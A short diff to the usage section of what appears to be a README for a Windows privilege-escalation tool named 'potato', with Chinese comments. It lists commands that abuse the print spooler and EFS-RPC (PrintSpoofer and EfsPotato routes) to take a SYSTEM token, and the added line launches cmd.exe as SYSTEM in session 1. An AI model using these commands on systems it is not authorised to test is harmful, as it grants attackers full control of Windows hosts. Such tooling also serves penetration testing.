@@ -46,6 +46,7 @@ potato run C:\Windows\System32\cmd.exe /c whoami   # spooler 触发 -> 以 SYSTE
 potato efs                         # EFS-RPC 触发（EfsPotato 路线）-> 直接把 SYSTEM 令牌塞进会话
 potato efs cmd.exe /c whoami       # EFS-RPC 触发 -> 以 SYSTEM 起进程
 potato up PrintSpoofer -i          # 直接跑上游原生 EXE（内存加载，见 bin/upstream/README.md）
+potato up PrintSpoofer -d 1 -c "cmd.exe /c whoami"   # 会话 1 上以 SYSTEM 起进程（实测 OK）
 
 ```
 
